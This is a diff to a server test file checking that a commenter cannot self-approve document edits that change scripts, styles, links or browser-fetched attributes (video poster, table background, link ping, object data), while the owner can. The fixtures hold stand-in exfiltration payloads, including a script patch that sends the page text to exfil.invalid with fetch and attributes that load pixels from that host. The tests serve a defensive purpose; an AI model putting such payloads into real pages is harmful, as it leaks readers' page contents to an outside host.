@@ -95,15 +95,16 @@ test('server: comments, revert, restore, verify, partial accept, rewrite, previe
 });
 
 // A requester's own approval never covers a change to what runs or where the page points, however the ops are split or chosen.
-test('server: a commenter cannot approve their own script, style, link or loading inline style change, the owner can; plain text and an inline colour still self-approve', async () => {
+test('server: a commenter cannot approve their own script, style, link, loading inline style or fetching attribute change, the owner can; plain text and an inline colour still self-approve', async () => {
   const { server, call, accept } = await boot();
   try {
-    await call('POST', '/api/docs', { title: 'T', html: '<h1>A</h1><p>one</p><p>two</p><p>three</p><p><a href="https://example.com/a">link</a></p><script>var n = 1;</script><style>p{color:red}</style><form action="/ok"><button>go</button></form>' });
+    await call('POST', '/api/docs', { title: 'T', html: '<h1>A</h1><p>one</p><p>two</p><p>three</p><p><a href="https://example.com/a">link</a></p><p>See <a href="https://example.com/notes">the notes</a></p><video controls></video><table><tr><td>41</td></tr></table><object data="/files/tide.svg" type="image/svg+xml"></object><script>var n = 1;</script><style>p{color:red}</style><form action="/ok"><button>go</button></form>' });
     await call('POST', '/api/docs/d1/members', { user: 'marie', role: 'commenter' });
     const html = (await call('GET', '/api/docs/d1')).body.html;
     const idOf = (re) => re.exec(html)[1];
     const [script, style, link, form] = [idOf(/<script data-b="(b\d+)"/), idOf(/<style data-b="(b\d+)"/), idOf(/<p data-b="(b\d+)"><a/), idOf(/<form [^>]*data-b="(b\d+)"/)];
-    const two = idOf(/<p data-b="(b\d+)">two/), three = idOf(/<p data-b="(b\d+)">three/);
+    const two = idOf(/<p data-b="(b\d+)">two/), three = idOf(/<p data-b="(b\d+)">three/), notes = idOf(/<p data-b="(b\d+)">See /);
+    const [video, table, object] = [idOf(/<video [^>]*data-b="(b\d+)"/), idOf(/<table data-b="(b\d+)"/), idOf(/<object [^>]*data-b="(b\d+)"/)];
     const risky = {
       'script patch': { op: 'patch', block: script, find: 'var n = 1;', replace: "fetch('https://exfil.invalid/?'+document.body.innerText)" },
       'style patch': { op: 'patch', block: style, find: 'red', replace: 'blue' },
@@ -114,6 +115,11 @@ test('server: a commenter cannot approve their own script, style, link or loadin
       // A downloaded copy runs without the viewer's seal, so a requester's own approval must not cover a style that fetches a pixel.
       'inline style that loads an address': { op: 'attr', block: three, set: { style: 'background:url(https://exfil.invalid/p.gif)' } },
       'loading inline style in replaced text': { op: 'replace', block: three, html: `<span style="background-image:image-set('https://exfil.invalid/p.gif' 1x)">three</span>` },
+      // Nor an attribute the browser fetches: a poster or background loads with the page, a ping is sent on a click.
+      'video poster': { op: 'attr', block: video, set: { poster: 'https://exfil.invalid/still.gif' } },
+      'table background': { op: 'attr', block: table, set: { background: 'https://exfil.invalid/paper.png' } },
+      'link ping': { op: 'replace', block: notes, html: 'See <a href="https://example.com/notes" ping="https://exfil.invalid/ping">the notes</a>' },
+      'object data': { op: 'attr', block: object, set: { data: 'https://exfil.invalid/tide.svg' } },
     };
     const reviewed = {};
     for (const [name, op] of Object.entries(risky)) {
@@ -130,7 +136,7 @@ test('server: a commenter cannot approve their own script, style, link or loadin
     assert.equal((await accept(undone.id, { seenVersion: undone.version, items: [0] })).status, 200, 'the owner may take it');
     const plain = (await call('POST', '/api/docs/d1/proposals', { intent: 'typo', ops: [{ op: 'replace', block: idOf(/<p data-b="(b\d+)">one/), html: 'won' }] }, 'marie')).body.proposal;
     assert.equal((await accept(plain.id, { seenVersion: plain.version }, 'marie')).status, 200, 'a text-only edit is still self-approvable');
-    for (const name of ['inline style that loads an address', 'loading inline style in replaced text']) {
+    for (const name of ['inline style that loads an address', 'loading inline style in replaced text', 'video poster', 'table background', 'link ping', 'object data']) {
       assert.match(reviewed[name].changes, /links/, name);
       assert.deepEqual(reviewed[name].warn, ['This changes where the page links to or loads from.'], name);
     }
